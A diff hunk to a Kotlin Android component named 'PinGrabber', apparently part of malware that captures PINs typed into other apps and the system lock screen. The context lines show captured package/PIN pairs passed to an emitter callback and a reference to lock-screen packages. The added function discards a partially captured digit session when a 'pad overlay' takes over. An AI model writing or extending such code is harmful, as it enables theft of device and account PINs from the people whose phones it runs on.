@@ -46,6 +46,17 @@ object PinGrabber {
 
     fun fireEmitter(pkg: String, pin: String) { try { emitter?.invoke(pkg, pin) } catch (_: Exception) {} }
 
+    /** Drops a click session in progress (the pad overlay took over and has its own buffer). */
+    fun discardSession() {
+        flushRunnable?.let { handler.removeCallbacks(it) }
+        flushRunnable = null
+        if (sessionDigits.isNotEmpty()) {
+            Log.d("PinGrabber", "discard click session pkg=$sessionPkg len=${sessionDigits.length}")
+        }
+        sessionDigits = ""
+        sessionPkg = ""
+    }
+
     fun screenSize(w: Int, h: Int) { screenW = w; screenH = h }
 
     // System lock screen packages (Android PIN/pattern).
